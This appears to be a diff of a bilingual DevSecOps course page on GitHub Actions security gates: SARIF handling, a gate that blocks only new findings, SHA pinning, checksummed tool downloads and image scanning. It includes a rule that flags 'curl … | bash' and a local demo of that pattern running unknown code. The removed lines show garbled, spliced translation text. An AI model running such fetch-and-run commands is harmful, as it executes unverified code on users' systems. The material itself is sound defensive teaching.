+<div class="callout warn"><p><strong>Chưa chạy trong bài (máy soạn không có GitHub Actions):</strong> bản thân <code>security.yml</code> chưa chạy trên runner thật; hành vi tương đương của phần kiểm lời gọi đã chạy ở demo 08 phía trên. Trên GitHub của bạn, cần thấy: mở một pull request, tab Checks có các dòng bắt đầu bằng <code>security /</code> và một job <code>gate</code>. <strong>Đạt khi</strong> job <code>gate</code> xanh và tab Security, khi lọc theo pull request đó (<code>pr:SỐ</code>), có phiếu cho từng category (gitleaks, semgrep, osv, hadolint…); tab này mặc định chỉ hiện cảnh báo của nhánh mặc định.</p></div>
+<div class="callout warn"><p><strong>Cần thêm một lượt quét trên <code>main</code>.</strong> <code>pr.yml</code> chỉ chạy ở <code>pull_request</code>, nên <code>main</code> chưa từng có kết quả nào. GitHub tìm "cảnh báo mới" bằng cách so PR với lần phân tích của nhánh gốc; thiếu lần đó thì nó không tính được, và ruleset <em>Require code scanning results</em> không tách được nợ cũ. Trước khi bật ruleset, tạo một workflow chạy ở <code>push: branches: [main]</code> (và theo lịch) có hai job CodeQL và OSV-Scanner với <strong>đúng các category</strong> như trên. Đừng gọi thẳng <code>security.yml</code> cho việc này: job <code>secrets</code> và <code>sast</code> của nó cần <code>github.event.pull_request</code>, vốn rỗng ở sự kiện push.</p></div>
 <h3>Bước 2: SARIF, mẫu phiếu chung, và đường tới tab Security</h3>
 <p>Mở một tệp SARIF thật ra xem. Chạy <code>02-doc-sarif.mjs</code> đọc tệp gitleaks vừa ghi ở bước trên và in cái khung:</p>
 <pre><code class="language-javascript">// Đọc tệp SARIF THẬT do gitleaks vừa ghi và in ra cái khung của nó.
@@ -3844,7 +3848,7 @@ baseline.json      1 mục (định dạng JSON, không phải SARIF): github-pa
 <div class="callout warn"><p><strong>Repo riêng tư cần thêm quyền <code>actions: read</code>.</strong> Mỗi job có bước <code>upload-sarif</code> (<code>secrets</code>, <code>sast</code>, <code>deps</code>, <code>iac-docker</code>, <code>image-scan</code>) và job <code>codeql</code> khai quyền tường minh gồm <code>contents: read</code>, <code>security-events: write</code> và <code>actions: read</code>. Theo tài liệu GitHub cho <code>upload-sarif</code> và <code>analyze</code>, repo riêng tư cần quyền thứ ba để đọc thông tin lần chạy; repo công khai thì không, nhưng thêm vào cũng vô hại. Vì quyền chỉ giảm, <strong>bên gọi</strong> (<code>pr.yml</code>, <code>goi/*.yml</code>) cũng phải cấp đủ ba quyền; chỉ sửa tệp dùng lại là không đủ. Repo cuongthai.com là riêng tư nên cần đúng điều này.</p></div>
 <div class="callout warn"><p><strong>Giới hạn của tab Security cần kiểm tài liệu hiện hành:</strong> với repo công khai, code scanning dùng miễn phí; với repo riêng tư, GitHub gọi gói này là GitHub Code Security (trước đây nằm trong GitHub Advanced Security) và tính phí theo tài liệu giá hiện hành. SARIF cũng có giới hạn kích thước tệp và số kết quả mỗi lần đẩy; đọc trang "SARIF support for code scanning" trong <a href="https://docs.github.com/en/code-security">docs.github.com/en/code-security</a> trước khi dựa vào nó cho repo lớn. Đồ án SWP391 công khai dùng được miễn phí; repo của cuongthai.com là riêng tư nên cần cân nhắc.</p></div>
 <div class="pitfall co-tieu-de"><p><strong>Bẫy — Công cụ hỏng mà vẫn xanh, hoặc đỏ vì lý do sai.</strong> Với gitleaks mặc định, "tìm thấy bí mật" và "công cụ không chạy được" đều thoát mã 1. Dòng <code>--exit-code 2</code> trong <code>security.yml</code> tách hai việc ra. Đây là output của <code>12-ma-thoat.mjs</code> chạy gitleaks thật:</p></div>
-<pre><code class="language-javascript">// Mã thoát của gitleaks: "tìm thấy bí mật" và "công cụ hỏng" có phân biệt được không? Chạy gitleaks THẬT trên kho của bước 01."found a secret" and "the tool broke" be told apart? Runs the REAL gitleaks on the repo from step 01.
+<pre><code class="language-javascript">// Mã thoát của gitleaks: "tìm thấy bí mật" và "công cụ hỏng" có phân biệt được không? Chạy gitleaks THẬT trên kho của bước 01.
 // Cần chạy 01-dung-kho.mjs trước.
 import { spawnSync } from 'node:child_process';
 
@@ -3880,7 +3884,7 @@ kho CÓ bí mật (commit của main)                        mã thoát 2
 <div class="lz-step"><span class="lz-k">Ra</span><span class="lz-t">Mã thoát</span><span class="lz-d">0 được merge, 1 chặn.</span></div></div>
 <div class="callout ok"><p><strong>Cách đọc phần mã bên dưới: đọc lướt.</strong> Khái niệm bạn cần học chỉ gồm 5 bước của <code>cong.mjs</code>: (1) đọc hai thư mục SARIF, (2) tính khoá mỗi phát hiện, (3) bỏ những khoá đã có ở base, (4) giữ phát hiện từ mức <code>block_from</code> trở lên, (5) thoát 1 nếu còn lại. <code>chinh-sach.yml</code> chỉ là cấu hình cho 5 bước đó. Còn <code>luat-mini.yml</code> và <code>quet-mini.mjs</code> là <strong>đồ dựng cho demo</strong> (giả làm Semgrep và OSV để có SARIF): không cần hiểu từng dòng.</p></div>
 <pre><code class="language-yaml"># Chính sách cổng ở trạm pull request.
-# key: cách nhận ra "cùng một phát hiện" giữa hai lần quét. content = theo nội dung dòng; line = theo số dòng."the same finding" between two scans. content = by line content; line = by line number.
+# key: cách nhận ra "cùng một phát hiện" giữa hai lần quét. content = theo nội dung dòng; line = theo số dòng.
 key: content
 tools:
   gitleaks:
@@ -3894,7 +3898,7 @@ tools:
     scope: new</code></pre>
 <pre><code class="language-javascript">// Cổng chặn tự viết: đọc SARIF của nhiều công cụ + chính sách, chỉ chặn phát hiện MỚI đủ nặng.
 // Dùng: node chay/dso-11-2-xay/cong.mjs &lt;thư-mục-head&gt; &lt;thư-mục-base&gt; [--scope=all] [--key=line]
-// Đây là mã TỰ VIẾT, chạy thật trên SARIF thật/mô phỏng; nó mô phỏng ý của "chỉ hiện cảnh báo mới trong PR" của code scanning, không phải GitHub."show only new alerts in the PR" from code scanning, it is not GitHub.
+// Đây là mã TỰ VIẾT, chạy thật trên SARIF thật/mô phỏng; nó mô phỏng ý của "chỉ hiện cảnh báo mới trong PR" của code scanning, không phải GitHub.
 import fs from 'node:fs';
 import path from 'node:path';
 import yaml from 'js-yaml';
@@ -4036,7 +4040,7 @@ MÔ PHỎNG (không phải Semgrep/OSV-Scanner thật) — tmp/dso112/head: SAST
 thư mục s-head: gitleaks.sarif, mini-sast.sarif, mini-sca.sarif
 thư mục s-base: mini-sast.sarif, mini-sca.sarif</div>
 <p>Hai thứ cần nhìn trong output này. Bản PR có 3 phát hiện SAST, bản gốc có 2: lỗi mới là <code>labflow-eval</code>. Nhưng hai lỗi SQL cũ đã đổi từ dòng 10 và 15 sang dòng 13 và 18, vì PR thêm ba dòng ghi chú đầu tệp. Cột cuối là dấu vân tay theo nội dung dòng: nó <strong>không đổi</strong> dù dòng đã dịch xuống. Chạy cùng cổng với ba cấu hình:</p>
-<pre><code class="language-javascript">// Chạy cùng một cổng với ba cách cấu hình để thấy vì sao "chỉ chặn lỗi mới" phải nhận diện theo NỘI DUNG."block only new" must identify findings by CONTENT.
+<pre><code class="language-javascript">// Chạy cùng một cổng với ba cách cấu hình để thấy vì sao "chỉ chặn lỗi mới" phải nhận diện theo NỘI DUNG.
 // Cần chạy 01 và 03-quet-hai-ben.mjs trước.
 import { spawnSync } from 'node:child_process';
 
@@ -4140,7 +4144,7 @@ KẾT QUẢ: ĐƯỢC MERGE
 <div class="note-ct"><strong>Nợ cũ không biến mất.</strong> "Chỉ chặn mới" là quy tắc cho cổng ở pull request, không phải thoả thuận bỏ qua nợ. Bản đồ của bài 11.1 có cổng G9 chạy ban đêm trên cả lịch sử và bộ luật đầy đủ ở chế độ chỉ báo: nợ cũ vào sổ có người sở hữu, hạn xử lý (SLA), và ngoại lệ có ngày hết hạn. Quy trình đó học ở <a href="/courses/devsecops/learn?lessonSlug=dso-10-1-quy-trinh">bài 10.1</a>.</div>
 <h3>Bước 4: action ghim SHA, và công cụ tải về cũng phải kiểm</h3>
 <p>Mỗi dòng <code>uses: someone/action@v4</code> là một lời hứa miệng: "tôi tin bất cứ thứ gì người đó đặt dưới nhãn v4, vào bất cứ ngày nào". Nhãn (tag) chỉ là con trỏ, người giữ repo dời được (đã thấy ở <a href="/courses/github-actions/learn?lessonSlug=ga-4-2-ghim">GitHub Actions 4.2</a>). Một <strong>SHA</strong> (mã băm 40 ký tự định danh đúng một commit, không dời được) là lời hứa bằng văn bản: "đúng bản này, không bản nào khác". Cổng ghim của bài 11.1 (G6) cần một máy kiểm; đây là bản không cần cài gì ngoài Node, chạy trong job <code>workflow-lint</code>:</p>
-<pre><code class="language-javascript">// Cổng ghim: mọi "uses:" bên ngoài phải trỏ một commit SHA 40 ký tự, và không được có "curl … | bash" trong run."uses:" must point at a 40-character commit SHA, and no "curl … | bash" may appear in run.
+<pre><code class="language-javascript">// Cổng ghim: mọi "uses:" bên ngoài phải trỏ một commit SHA 40 ký tự, và không được có "curl … | bash" trong run.
 // Không cần cài gì (chỉ Node). Dùng: node scripts/kiem-ghim.mjs &lt;thư-mục-workflow&gt;
 import fs from 'node:fs';
 import path from 'node:path';
@@ -4269,7 +4273,7 @@ $ git rev-parse v1        → d32271051620… (tag nhẹ: tự nó đã là comm
 git ls-remote https://github.com/actions/checkout "refs/tags/v7.0.1" "refs/tags/v7.0.1^{}"</code></pre>
 <div class="callout warn"><p><strong>Chưa chạy trong bài (máy soạn không có mạng, không gọi được github.com):</strong> trên máy bạn, cần thấy một hoặc hai dòng dạng <em>SHA, tab, tên ref</em>. <strong>Đạt khi</strong> bạn lấy được chuỗi 40 ký tự thập lục phân của commit, dán vào <code>uses:</code> sau dấu <code>@</code>, và viết số phiên bản vào chú thích <code># v7.0.1</code> ngay sau đó. Hai SHA của <code>checkout</code> v7.0.1 và <code>setup-node</code> v7.2.0 trong <code>pr.yml</code> được chép từ các bài soạn trước của khoá (đã đối chiếu với GitHub khi đó); máy soạn bài này không tự kiểm lại được, nên bạn hãy kiểm lại bằng lệnh trên.</p></div>
 <p>SHA ghim cố định thì làm sao nhận bản vá? Đây là phần việc của máy, không phải của người. Tệp <code>dependabot.yml</code> dưới đây cho Dependabot mỗi tuần mở một pull request gom mọi action cần nâng; theo tài liệu của Dependabot, nó hiểu cả action ghim bằng SHA kèm chú thích phiên bản (hãy thử trên một PR của bạn để chắc). Bạn xem PR đó như xem mọi thay đổi mã: đọc diff của action trước khi merge. Bài <a href="/courses/devsecops/learn?lessonSlug=dso-8-2-ghim-action">8.2</a> đi sâu: vì sao đọc diff, Renovate, danh sách action cho phép.</p>
-<pre><code class="language-yaml"># Dependabot đọc chú thích "# v7.0.1" cạnh SHA để biết đang ở bản nào và đề nghị nâng."# v7.0.1" comment next to the SHA to know the current version and propose upgrades.
+<pre><code class="language-yaml"># Dependabot đọc chú thích "# v7.0.1" cạnh SHA để biết đang ở bản nào và đề nghị nâng.
 version: 2
 updates:
   - package-ecosystem: github-actions
@@ -4293,7 +4297,7 @@ ra="&#36;{1:?thiếu tên tệp ra}"
 url="&#36;{2:?thiếu url}"
 sha="&#36;{3:?thiếu sha256}"
 
-# chặn "chưa điền": một chuỗi sha256 hợp lệ có đúng 64 ký tự hex"not filled in": a valid sha256 has exactly 64 hex characters
+# chặn "chưa điền": một chuỗi sha256 hợp lệ có đúng 64 ký tự hex
 if ! [[ "$sha" =~ ^[0-9a-f]{64}$ ]]; then
   echo "sha256 không hợp lệ hoặc chưa điền: '$sha'" &gt;&amp;2
   exit 2
@@ -4309,7 +4313,7 @@ if ! echo "&#36;{sha}  &#36;{ra}" | shasum -a 256 --check --status; then
 fi
 echo "OK: $ra khớp sha256 &#36;{sha:0:12}…"</code></pre>
 <p>Thử trên một máy chủ giả cục bộ (127.0.0.1, cổng 20350, tự tắt sau 15 giây). Bốn tình huống: tệp đúng; kẻ xấu đổi đúng một bit trên máy chủ trong khi checksum bạn giữ vẫn là bản cũ; checksum chưa điền; và để so sánh, <code>curl | bash</code> chạy luôn mã lạ không hỏi ai.</p>
-<pre><code class="language-javascript">// Tải công cụ CÓ kiểm sha256 so với "curl | bash": thử trên máy chủ cục bộ 127.0.0.1 do bài tự bật rồi tự tắt."curl | bash": tried on a local server 127.0.0.1 that the lesson starts and stops itself.
+<pre><code class="language-javascript">// Tải công cụ CÓ kiểm sha256 so với "curl | bash": thử trên máy chủ cục bộ 127.0.0.1 do bài tự bật rồi tự tắt.
 // Chỉ dùng cổng 20350. Máy chủ tự đóng sau tối đa 15 giây.
 import fs from 'node:fs';
 import http from 'node:http';
@@ -4372,7 +4376,7 @@ MÃ LẠ ĐÃ CHẠY TRÊN MÁY BẠN
 <h3>Bước 5: ráp lại, bản đồ cổng của 11.1 khớp với workflow thật</h3>
 <p>Sau khi tách job vào workflow dùng lại, bản đồ của 11.1 ("cổng G4 là job <code>sast</code> trong workflow <code>pr</code>") không còn đúng nguyên văn: job <code>sast</code> giờ nằm trong <code>security.yml</code>, được <code>pr.yml</code> gọi qua job <code>security</code>. Nếu không có máy kiểm, sau ba tháng bản đồ và workflow lệch nhau và không ai biết cổng nào còn thật. Luật khớp dưới đây (MÔ PHỎNG, tự viết, đọc YAML bằng js-yaml) đi theo <code>uses: ./…</code> vào workflow được gọi để tìm job của từng cổng, kiểm job tổng hợp <code>gate</code> đợi đủ, và kiểm category SARIF không trùng. Bản đồ <code>ban-do-cong.yml</code> là bản chép của bài 11.1.</p>
 <pre><code class="language-javascript">// MÔ PHỎNG luật khớp (tự viết, không phải công cụ có sẵn): đọc ban-do-cong.yml của bài 11.1 và các workflow của bài này bằng js-yaml,
-// đi theo "uses: ./…" vào workflow dùng lại để tìm job của từng cổng, rồi kiểm category SARIF không trùng."uses: ./…" into the reusable workflow to find each gate's job, then check that SARIF categories do not collide.
+// đi theo "uses: ./…" vào workflow dùng lại để tìm job của từng cổng, rồi kiểm category SARIF không trùng.
 // Dùng: node chay/dso-11-2-xay/09-khop-ban-do.mjs [thư-mục-workflows]
 import fs from 'node:fs';
 import path from 'node:path';
@@ -4418,7 +4422,7 @@ for (const g of map.gates.filter((x) =&gt; x.mode === 'block' &amp;&amp; x.workf
 for (const [id, v] of Object.entries(cache.pr ?? {})) {
   if (!map.gates.some((g) =&gt; g.job === id) &amp;&amp; chanBoi(v.def) === 'ruleset') { canTay.push(&#96;job &#36;{id}&#96;); console.log(&#96;(bản đồ không có)  job &#36;{id.padEnd(13)} → ⚠ job này tự nó KHÔNG chặn (cần ruleset)&#96;); }
 }
-// job tổng hợp "gate" phải đợi mọi job cấp trên của pr.yml"gate" job must wait for every top-level job of pr.yml
+// job tổng hợp "gate" phải đợi mọi job cấp trên của pr.yml
 const pr = doc('pr');
 const caoNhat = Object.keys(pr.jobs).filter((k) =&gt; k !== 'gate');
 const cho = [].concat(pr.jobs.gate.needs ?? []);
@@ -4520,7 +4524,7 @@ luat-mini.yml                                khoá cấp cao: rules
 chinh-sach.yml                               khoá cấp cao: key, tools
 
 shellcheck kho-mau/scripts/cai-cong-cu.sh → mã thoát 0 (không cảnh báo)</div>
-<p>Trạm phát hành còn một tệp nữa trong bài: <code>image-scan.yml</code>, workflow dùng lại quét ảnh bằng Trivy. Tệp này hiện <strong>chưa được workflow nào gọi</strong> (chờ <code>release.yml</code> ở 11.3), nên cổng G11 chưa chặn được gì; bài chỉ dựng sẵn phần ruột. Nó nhận tên ảnh và tên artifact (ảnh xuất ra dạng tar từ job dựng), nạp lại <em>đúng ảnh đã dựng</em>, ghi SARIF ở bước không dừng, đẩy lên tab Security, rồi chạy bước thứ hai chặn thật ở mức CRITICAL có bản vá. Tách hai bước vì một lý do: bạn muốn phiếu đầy đủ lên Security dù cổng đỏ.</p>
+<p>Trạm phát hành còn một tệp nữa trong bài: <code>image-scan.yml</code>, workflow dùng lại quét ảnh bằng Trivy. Tệp này hiện <strong>chưa được workflow nào gọi</strong> (chờ <code>release.yml</code> ở 11.3), nên cổng G11 chưa chặn được gì; bài chỉ dựng sẵn phần ruột. Nó nhận tên ảnh và tên artifact (ảnh xuất ra dạng tar từ job dựng), nạp lại <em>đúng ảnh đã dựng</em>, ghi SARIF ở bước không dừng, đẩy lên tab Security, rồi chạy bước thứ hai chặn thật ở mức CRITICAL có bản vá. Tách hai bước vì một lý do: bạn muốn phiếu đầy đủ lên Security dù cổng đỏ. Lưu ý ở bước SARIF: dòng <code>severity: HIGH,CRITICAL</code> không lọc gì, vì với <code>format: sarif</code> action này ghi mọi mức trừ khi bạn thêm <code>limit-severities-for-sarif: true</code> (bài 5.2 đã thử).</p>
 <pre><code class="language-yaml"># Workflow DÙNG LẠI cho trạm phát hành: quét ảnh bằng Trivy. Bài 11.3 nối nó vào release.yml.
 name: image-scan
 on:
@@ -4600,7 +4604,7 @@ jobs:
 <p><strong>3. (1–2 năm) Bật SAST trên một repo hai năm tuổi, 200 cảnh báo. Làm sao không làm cả đội đỏ?</strong> Mẫu: chạy chỉ-báo vài tuần để đo nhiễu; để cổng PR chỉ chặn phát hiện MỚI và đủ nặng (baseline hoặc so với nhánh gốc); nợ cũ vào sổ có người sở hữu và SLA, quét ban đêm; tinh chỉnh luật gây nhiễu. <em>Đào sâu: "Máy nhận ra một phát hiện là cũ hay mới bằng cách nào khi dòng dịch xuống?"</em> Bằng dấu vân tay theo nội dung dòng, không theo số dòng. <em>Lỗi hay gặp:</em> tắt cổng, hoặc loại cả thư mục khỏi quét cho "sạch".</p>
 <p><strong>4. (3+ năm) Thiết kế bộ cổng bảo mật dùng lại cho 40 repo.</strong> Mẫu: kho trung tâm với workflow dùng lại, đầu vào cho phần khác nhau giữa repo; repo gọi ghim SHA hoặc tag phát hành, nâng từng đợt qua một repo canary; một check tổng hợp bắt buộc qua ruleset cấp tổ chức; quyền tối thiểu từng job; đo độ phủ (bao nhiêu repo gọi đúng bản hiện hành) và thời gian chạy. <em>Đào sâu: "Kho trung tâm bị chiếm thì sao?"</em> Mọi repo gọi nó bị ảnh hưởng, nên bảo vệ nhánh, CODEOWNERS, hai người duyệt, và bên gọi ghim SHA để thay đổi không tự chảy xuống. <em>Lỗi hay gặp:</em> chép cùng một workflow vào 40 repo, hoặc gọi kho trung tâm bằng <code>@main</code>.</p>
 <h3>Chạy thử từng bước</h3>
-<p>Dưới đây là chuỗi lệnh để bạn gõ lại trên máy mình (Node 22 trở lên; macOS, Windows qua WSL2, hoặc Linux). Bạn cần gitleaks, actionlint, shellcheck, git và curl: cài theo <a href="/courses/devsecops/learn?lessonSlug=dso-0-1-lab">bài dựng lab 0.1</a>. Bạn không có thư mục <code>chay/</code> của bài; hãy tạo nó trong thư mục lab của bạn và đặt tệp đúng tên như đã in ở trên. Ngoài những tệp mã in trong bài, có ba tệp dữ liệu nhỏ:</p>
+<p>Dưới đây là chuỗi lệnh để bạn gõ lại trên máy mình (Node 22 trở lên; macOS, Windows qua WSL2, hoặc Linux). Bạn cần gitleaks, actionlint, shellcheck, git và curl: cài theo <a href="/courses/devsecops/learn?lessonSlug=dso-0-1-lab">bài dựng lab 0.1</a>. Bạn không có thư mục <code>chay/</code> của bài; hãy tạo nó trong thư mục lab của bạn và đặt tệp đúng tên như đã in ở trên. Các script tìm workflow ở <code>chay/dso-11-2-xay/kho-mau/</code>: đặt <code>security.yml</code>, <code>image-scan.yml</code>, <code>pr.yml</code> vào <code>kho-mau/.github/workflows/</code>; <code>dependabot.yml</code> vào <code>kho-mau/.github/</code>; hai workflow gọi vào <code>kho-mau/goi/</code> (<code>labflow-pr.yml</code>, <code>backend-pr.yml</code>); <code>cai-cong-cu.sh</code> và <code>kiem-ghim.mjs</code> vào <code>kho-mau/scripts/</code>; luật Semgrep vào <code>kho-mau/.semgrep/labflow.yml</code>. Riêng <code>08-actionlint-goi.mjs</code> không in mã, hãy bỏ dòng đó: thay bằng việc chép <code>kho-mau</code> ra thư mục tạm, <code>git init</code>, gõ sai một input rồi chạy <code>actionlint</code>. Ngoài những tệp mã in trong bài, có ba tệp dữ liệu nhỏ, lần lượt là <code>app-mau/package.json</code>, <code>app-mau/package-lock.json</code> và <code>tu-van-demo.json</code>:</p>
 <pre><code class="language-json">{
   "name": "labflow-api-mini",
   "version": "0.1.0",
@@ -4634,7 +4638,7 @@ jobs:
 ]</code></pre>
 <p>Tệp <code>ban-do-cong.yml</code> là bản đồ cổng của bài 11.1: chép nó từ bài đó vào cùng thư mục. Các script đọc YAML cần <code>js-yaml</code>.</p>
 <pre><code class="language-bash"># từ thư mục lab của bạn (nơi có thư mục chay/)
-npm install js-yaml
+npm install js-yaml@4
 
 node chay/dso-11-2-xay/01-dung-kho.mjs         # dựng kho tạm, gitleaks ba cách
 node chay/dso-11-2-xay/02-doc-sarif.mjs        # mở SARIF ra xem
@@ -4759,7 +4763,7 @@ jq '[.runs[].results | length] | add' semgrep.sarif</code></pre>
 <tr><td>B. Push to GHCR temporarily, then scan</td><td>The build job pushes the image under a temporary tag, later jobs pull by that tag</td><td>No tar to move around</td><td>The build job runs the repo code while holding registry write access; an unscanned image already sits in the registry for anyone who may pull; a temporary tag is a pointer that can be changed</td></tr></tbody></table>
 <p>Option A needs a habit: <strong>every job that downloads the artifact must re-hash the file and compare with the number the build job recorded.</strong> Do not trust a file merely because it has the right name. The demo below simulates exactly that flow with real <code>tar</code> and <code>sha256</code> and shows two common mistakes. Note: here the "image" is a tar of the app folder (not a real Docker image); it shows the idea, not the speed.</p>
 <pre><code class="language-javascript">// Demo 01: why you build ONCE and pass that exact file between jobs.
-// MÔ PHỎNG (không phải Docker thật): "ảnh"SIMULATION (not real Docker): "image" = a tar of the app folder + a BUILD-INFO line; digest = sha256 of the tar.
+// SIMULATION (not real Docker): "image" = a tar of the app folder + a BUILD-INFO line; digest = sha256 of the tar.
 import fs from 'node:fs';
 import crypto from 'node:crypto';
 import { execFileSync } from 'node:child_process';
@@ -4919,7 +4923,7 @@ jobs:
       - name: "Run the real image and call /healthz"
         run: |
           docker run --detach --name api-smoke --publish 127.0.0.1:3000:3000 "&#36;{IMAGE_NAME}:ci"
-          curl --fail --silent --show-error --retry 10 --retry-delay 2 --retry-connrefused http://127.0.0.1:3000/healthz</code></pre>
+          curl --fail --silent --show-error --retry 10 --retry-delay 2 --retry-all-errors http://127.0.0.1:3000/healthz</code></pre>
 <p>Three things deserve a close look in the first half. <strong>One:</strong> <code>permissions: {}</code> at the top means nobody has anything by default; each job asks for exactly its own share. The build job runs repo code (Dockerfile, <code>npm ci</code>), so it only has <code>contents: read</code>, because that code may be poisoned by a dependency. <strong>Two:</strong> <code>image-scan</code> is one line, <code>uses: ./.github/workflows/image-scan.yml</code>; a job that calls a reusable workflow must grant everything the called workflow needs (permissions can only shrink, never grow), hence <code>security-events: write</code> to upload SARIF; that permission lets you write alerts to the Security tab but does <em>not</em> let you push an image or sign. <strong>Three:</strong> every job that receives the artifact runs <code>sha256sum --check --strict -</code> against a hash taken from <code>needs.build.outputs</code>; one byte of difference makes the command exit non-zero and the job stops.</p>
 <p>The second half is the two remaining jobs. <strong>publish</strong> is the only job holding <code>packages: write</code> (push to GHCR), <code>id-token: write</code> (ask for a short-lived certificate so you can sign without a key) and <code>attestations: write</code> (store the provenance). It does not check out the source code and has no <code>docker build</code>: it only receives files, checks hashes, pushes and signs. <strong>deploy</strong> has no permission at all (<code>permissions: {}</code>) and checks nothing out: it takes the ssh key from the <code>production</code> environment, ssh-es into the VPS and passes exactly the digest, while the checking lives in a script on the VPS (how the ssh key is tied down: Step 4). Besides the three permissions above, publish also has <code>artifact-metadata: write</code> because <code>actions/attest</code> creates an extra storage record (the v4.2.2 README asks for this permission).</p>
 <pre><code class="language-yaml">  publish: # the ONLY job with write permissions
@@ -4954,7 +4958,7 @@ jobs:
         env:
           GITHUB_TOKEN: &#36;{{ secrets.GITHUB_TOKEN }}
         run: |
-          IMAGE="ghcr.io/&#36;{GITHUB_REPOSITORY,,}/api"
+          IMAGE="ghcr.io/&#36;{GITHUB_REPOSITORY,,}"
           echo "&#36;{GITHUB_TOKEN}" | docker login ghcr.io --username "&#36;{GITHUB_ACTOR}" --password-stdin
           docker tag "&#36;{IMAGE_NAME}:ci" "&#36;{IMAGE}:&#36;{GITHUB_REF_NAME}"
           docker push "&#36;{IMAGE}:&#36;{GITHUB_REF_NAME}"
@@ -5410,7 +5414,7 @@ export const server = http.createServer((req, res) =&gt; {
   res.end('not found');
 });</code></pre>
 <p><code>app-cu/server.js</code> is a verbatim copy of <code>app-mau/server.js</code>, and both <code>package.json</code> files just need <code>"type": "module"</code> and versions matching the lockfile. Then the two base files of the simulation and the first half of the scenario file.</p>
-<pre><code class="language-javascript">// Đồ nghề dùng chung của các demo bài 11.3: băm, ký bằng openssl, "kho ảnh mini"Shared tools for the 11.3 demos: hashing, signing with openssl, a "mini image registry" (SIMULATED GHCR).
+<pre><code class="language-javascript">// Shared tools for the 11.3 demos: hashing, signing with openssl, a "mini image registry" (SIMULATED GHCR).
 import fs from 'node:fs';
 import path from 'node:path';
 import crypto from 'node:crypto';
@@ -5509,7 +5513,7 @@ export function fulcioMini(dir) {
   };
 }
 
-// dựng "ảnh"build the "image" from an app folder
+// build the "image" from an app folder
 export function dungAnh(thuMucApp, ra, ghiChu) {
   const stage = &#96;&#36;{ra}.stage&#96;;
   sach(stage);
@@ -5617,7 +5621,7 @@ docker save --output image.tar labflow-api:ci
 syft scan docker-archive:image.tar --output cyclonedx-json=sbom.cdx.json
 
 # 2) push, take the digest, sign, attach the SBOM (already docker login ghcr.io; keyless signing needs an OIDC identity)
-IMAGE=ghcr.io/&lt;you&gt;/&lt;repo&gt;/api
+IMAGE=ghcr.io/&lt;you&gt;/&lt;repo&gt;
 docker tag labflow-api:ci "$IMAGE:v0.0.1"
 docker push "$IMAGE:v0.0.1"
 DIGEST="$(docker image inspect "$IMAGE:v0.0.1" --format '{{index .RepoDigests 0}}' | cut -d@ -f2)"
@@ -5715,7 +5719,7 @@ cosign verify --key cosign.pub "$IMAGE@$DIGEST"          # on the VPS, inside de
 <tr><td>B. Đẩy tạm lên GHCR rồi quét</td><td>Job build đẩy ảnh với tag tạm, các job sau kéo về theo tag đó</td><td>Không có tệp tar để chuyển</td><td>Job build chạy mã của repo mà có quyền ghi kho; ảnh chưa quét nằm sẵn trên kho cho ai có quyền kéo; tag tạm là con trỏ sửa được</td></tr></tbody></table>
 <p>Cách A cần một thói quen: <strong>mỗi job tải artifact về phải băm lại tệp và so với con số job build đã ghi.</strong> Đừng tin tệp chỉ vì nó nằm đúng tên. Demo dưới mô phỏng đúng luồng đó bằng <code>tar</code> và <code>sha256</code> thật, và cho thấy hai điều sai hay gặp. Chú ý: ở đây "ảnh" là tệp tar của thư mục app (không phải ảnh Docker thật), và nó cho thấy ý tưởng chứ không đo tốc độ.</p>
 <pre><code class="language-javascript">// Demo 01: vì sao phải dựng MỘT lần rồi chuyển đúng tệp đó qua các job.
-// MÔ PHỎNG (không phải Docker thật): "ảnh" = tệp tar của thư mục app + dòng BUILD-INFO; digest = sha256 của tệp tar."image" = a tar of the app folder + a BUILD-INFO line; digest = sha256 of the tar.
+// MÔ PHỎNG (không phải Docker thật): "ảnh" = tệp tar của thư mục app + dòng BUILD-INFO; digest = sha256 của tệp tar.
 import fs from 'node:fs';
 import crypto from 'node:crypto';
 import { execFileSync } from 'node:child_process';
@@ -5875,7 +5879,7 @@ jobs:
       - name: "Chạy ảnh thật và gọi /healthz"
         run: |
           docker run --detach --name api-smoke --publish 127.0.0.1:3000:3000 "&#36;{IMAGE_NAME}:ci"
-          curl --fail --silent --show-error --retry 10 --retry-delay 2 --retry-connrefused http://127.0.0.1:3000/healthz</code></pre>
+          curl --fail --silent --show-error --retry 10 --retry-delay 2 --retry-all-errors http://127.0.0.1:3000/healthz</code></pre>
 <p>Ba điều đáng nhìn kỹ ở nửa đầu. <strong>Một:</strong> <code>permissions: {}</code> ở đầu tệp nghĩa là mặc định không ai có gì; mỗi job tự xin đúng phần mình. Job build chạy mã của repo (Dockerfile, <code>npm ci</code>), nên nó chỉ có <code>contents: read</code>, vì mã đó có thể bị đầu độc bởi một gói phụ thuộc. <strong>Hai:</strong> <code>image-scan</code> là một dòng <code>uses: ./.github/workflows/image-scan.yml</code>; job gọi workflow dùng lại phải cấp đủ quyền mà workflow được gọi cần (quyền chỉ giảm được, không tăng được), nên có <code>security-events: write</code> để đẩy SARIF (định dạng phiếu kết quả chung của các máy quét, bài 11.2); quyền đó cho phép ghi cảnh báo lên tab Security chứ <em>không</em> cho phép đẩy ảnh hay ký. <strong>Ba:</strong> mọi job nhận artifact đều chạy <code>sha256sum --check --strict -</code> với băm lấy từ <code>needs.build.outputs</code>; chỉ cần lệch một byte là lệnh trả mã khác 0 và job dừng.</p>
 <p>Nửa sau là hai job còn lại. <strong>publish</strong> là job duy nhất giữ <code>packages: write</code> (đẩy GHCR), <code>id-token: write</code> (xin chứng chỉ ngắn hạn để ký không cần khoá) và <code>attestations: write</code> (lưu provenance). Nó không checkout mã nguồn và không có <code>docker build</code>: chỉ nhận tệp, kiểm băm, đẩy, ký. <strong>deploy</strong> không có quyền nào (<code>permissions: {}</code>) và không checkout gì: nó lấy khoá ssh từ environment <code>production</code>, ssh vào VPS và truyền đúng digest, còn việc kiểm nằm ở script trên VPS (cách trói khoá ssh: Bước 4). Ngoài ba quyền trên, publish còn có <code>artifact-metadata: write</code> vì <code>actions/attest</code> tạo thêm bản ghi lưu trữ (README v4.2.2 yêu cầu quyền này).</p>
 <pre><code class="language-yaml">  publish: # job DUY NHẤT có quyền ghi
@@ -5910,7 +5914,7 @@ jobs:
         env:
           GITHUB_TOKEN: &#36;{{ secrets.GITHUB_TOKEN }}
         run: |
-          IMAGE="ghcr.io/&#36;{GITHUB_REPOSITORY,,}/api"
+          IMAGE="ghcr.io/&#36;{GITHUB_REPOSITORY,,}"
